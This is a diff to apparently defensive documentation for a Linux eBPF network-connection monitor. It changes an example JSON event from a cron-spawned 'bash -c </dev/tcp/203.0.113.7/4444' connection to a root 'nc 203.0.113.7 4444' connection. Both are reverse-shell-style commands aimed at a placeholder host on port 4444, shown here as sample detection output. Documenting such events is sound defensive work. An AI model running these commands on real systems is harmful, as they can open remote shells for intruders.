@@ -164,7 +164,7 @@ Most `rule_*` fields are left out here and in the next example.
   "event_source": "LinuxEBPF:NetConnect",
   "event_process": 3179,
   "event_time": "2026-12-27T18:45:25.523419013Z",
-  "Image": "/usr/bin/bash",
+  "Image": "/usr/bin/nc.openbsd",
   "User": "root",
   "ProcessId": "3179",
   "Protocol": "tcp",
@@ -174,9 +174,9 @@ Most `rule_*` fields are left out here and in the next example.
   "DestinationIp": "203.0.113.7",
   "DestinationPort": "4444",
   "DestinationHostname": "",
-  "CommandLine": "bash -c </dev/tcp/203.0.113.7/4444",
-  "ParentImage": "/usr/sbin/cron",
-  "ParentCommandLine": "/usr/sbin/cron -f"
+  "CommandLine": "nc 203.0.113.7 4444",
+  "ParentImage": "/usr/bin/bash",
+  "ParentCommandLine": "bash"
 }
 ```
 
